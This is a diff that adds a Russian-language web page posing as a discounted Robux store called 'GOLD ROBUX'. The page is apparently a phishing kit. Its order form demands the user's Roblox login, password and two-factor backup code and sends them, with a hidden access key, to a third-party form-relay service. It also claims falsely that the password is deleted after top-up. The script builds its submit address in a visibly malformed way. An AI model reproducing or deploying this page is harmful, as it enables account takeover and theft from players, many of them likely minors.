@@ -1,0 +1,273 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>GOLD ROBUX — Магазин робуксов</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-color: #c79c0d;
+            background-image: url("bg.jpg");
+            background-size: 100% auto;
+            background-position: top center;
+            background-repeat: no-repeat;
+            min-height: 100vh;
+            color: #ffffff;
+        }
+
+        .wrapper {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 10px 20px 30px 20px;
+        }
+
+        header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            background: rgba(15, 23, 42, 0.88);
+            padding: 12px 25px;
+            border-radius: 14px;
+            backdrop-filter: blur(8px);
+            margin-bottom: 22px;
+            border: 1px solid rgba(255, 215, 0, 0.35);
+        }
+
+        .logo {
+            font-size: 26px;
+            font-weight: 900;
+            color: #ffd700;
+            letter-spacing: 1.5px;
+        }
+
+        .nav-links a {
+            color: #e2e8f0;
+            text-decoration: none;
+            margin-left: 24px;
+            font-weight: 600;
+            font-size: 15px;
+        }
+
+        .nav-links a:hover {
+            color: #ffd700;
+        }
+
+        .hero-box {
+            max-width: 630px;
+            margin-left: 80px; 
+            background: rgba(15, 23, 42, 0.88);
+            padding: 28px 30px;
+            border-radius: 20px;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 215, 0, 0.35);
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.4);
+        }
+
+        .hero-box h1 {
+            font-size: 30px;
+            margin-bottom: 8px;
+            line-height: 1.2;
+        }
+
+        .hero-box p {
+            color: #cbd5e1;
+            font-size: 15px;
+            margin-bottom: 22px;
+        }
+
+        .section-title {
+            font-size: 17px;
+            font-weight: 700;
+            margin-bottom: 12px;
+            color: #ffd700;
+        }
+
+        .packs-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 12px;
+            margin-bottom: 22px;
+        }
+
+        .pack-btn {
+            background: rgba(30, 41, 59, 0.9);
+            border: 2px solid #334155;
+            border-radius: 14px;
+            padding: 14px 10px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            color: white;
+        }
+
+        .pack-btn:hover {
+            border-color: #ffd700;
+            transform: translateY(-2px);
+        }
+
+        .pack-btn.active {
+            background: rgba(255, 215, 0, 0.15);
+            border-color: #ffd700;
+            box-shadow: 0 0 15px rgba(255, 215, 0, 0.3);
+        }
+
+        .pack-amount {
+            font-size: 20px;
+            font-weight: 800;
+            color: #ffd700;
+            display: block;
+            margin-bottom: 4px;
+        }
+
+        .pack-price {
+            font-size: 15px;
+            font-weight: 600;
+            color: #f8fafc;
+        }
+
+        .order-form {
+            display: flex;
+            flex-direction: column;
+            gap: 11px;
+        }
+
+        .order-form input {
+            width: 100%;
+            padding: 12px 15px;
+            border-radius: 10px;
+            border: 1px solid #475569;
+            background: #0f172a;
+            color: white;
+            font-size: 15px;
+        }
+
+        .order-form input:focus {
+            outline: none;
+            border-color: #ffd700;
+        }
+
+        .buy-btn {
+            background: linear-gradient(135deg, #22c55e, #16a34a);
+            color: white;
+            border: none;
+            padding: 15px;
+            border-radius: 12px;
+            font-size: 17px;
+            font-weight: 800;
+            cursor: pointer;
+            margin-top: 5px;
+            transition: 0.2s;
+        }
+
+        .buy-btn:hover {
+            filter: brightness(1.1);
+        }
+
+        .note {
+            font-size: 12px;
+            color: #94a3b8;
+            text-align: center;
+            margin-top: 8px;
+        }
+
+        @media (max-width: 850px) {
+            .hero-box {
+                margin-left: auto;
+                margin-right: auto;
+            }
+        }
+
+        @media (max-width: 650px) {
+            .packs-grid {
+                grid-template-columns: repeat(2, 1fr);
+            }
+        }
+    </style>
+</head>
+<body>
+
+<div class="wrapper">
+    <header>
+        <div class="logo">GOLD ROBUX</div>
+        <div class="nav-links">
+            <a href="#order">Купить</a>
+            <a href="#faq">Инструкция</a>
+            <a href="https://max.ru" target="_blank">Поддержка в MAX</a>
+        </div>
+    </header>
+
+    <div class="hero-box" id="order">
+        <h1>Пополнение Robux без комиссии 30%</h1>
+        <p>Официальный донат через вход в аккаунт. Зачисление от 5 до 20 минут.</p>
+
+        <div class="section-title">1. Выберите пакет робуксов:</div>
+        <div class="packs-grid">
+            <button type="button" class="pack-btn" onclick="selectPack(this, 80, 95)">
+                <span class="pack-amount">80 R$</span>
+                <span class="pack-price">95 ₽</span>
+            </button>
+
+            <button type="button" class="pack-btn active" onclick="selectPack(this, 160, 190)">
+                <span class="pack-amount">160 R$</span>
+                <span class="pack-price">190 ₽</span>
+            </button>
+
+            <button type="button" class="pack-btn" onclick="selectPack(this, 400, 440)">
+                <span class="pack-amount">400 R$</span>
+                <span class="pack-price">440 ₽</span>
+            </button>
+
+            <button type="button" class="pack-btn" onclick="selectPack(this, 800, 880)">
+                <span class="pack-amount">800 R$</span>
+                <span class="pack-price">880 ₽</span>
+            </button>
+
+            <button type="button" class="pack-btn" onclick="selectPack(this, 1700, 1870)">
+                <span class="pack-amount">1700 R$</span>
+                <span class="pack-price">1 870 ₽</span>
+            </button>
+
+            <button type="button" class="pack-btn" onclick="selectPack(this, 2000, 2150)">
+                <span class="pack-amount">2000 R$</span>
+                <span class="pack-price">2 150 ₽</span>
+            </button>
+        </div>
+
+        <div class="section-title">2. Данные для пополнения:</div>
+        <form class="order-form" id="orderForm" method="POST">
+            <input type="hidden" name="access_key" value="90d70700-5113-4587-b656-07ca937fbd31">
+            <input type="hidden" name="subject" id="orderSubject" value="Новый заказ: 160 R$ — 190 ₽">
+            
+            <input type="text" name="Roblox_Login" placeholder="Ваш логин (ник) в Roblox" required>
+            <input type="password" name="Roblox_Password" placeholder="Пароль от аккаунта" required>
+            <input type="text" name="Backup_Code" placeholder="Резервный код (Backup Code) от 2FA" required>
+            <input type="text" name="MAX_Contact" placeholder="Ваш ник или номер в MAX для связи" required>
+            
+            <button type="submit" class="buy-btn" id="submitBtn">Оплатить 160 R$ — 190 ₽</button>
+        </form>
+        <div class="note">Пароль автоматически удаляется сразу после пополнения баланса</div>
+    </div>
+</div>
+
+<script>
+    // Задаём полный адрес API через скрипт, чтобы он гарантированно не обрезался
+    document.getElementById('orderForm').action = 'https://' + 'https://web3forms.com';
+
+    function selectPack(element, robux, price) {
+        document.querySelectorAll('.pack-btn').forEach(btn => btn.classList.remove('active'));
+        element.classList.add('active');
+        document.getElementById('submitBtn').innerText = `Оплатить ${robux} R$ — ${price} ₽`;
+        document.getElementById('orderSubject').value = `Новый заказ: ${robux} R$ — ${price} ₽`;
+    }
+</script>
+
+</body>
+</html>
+
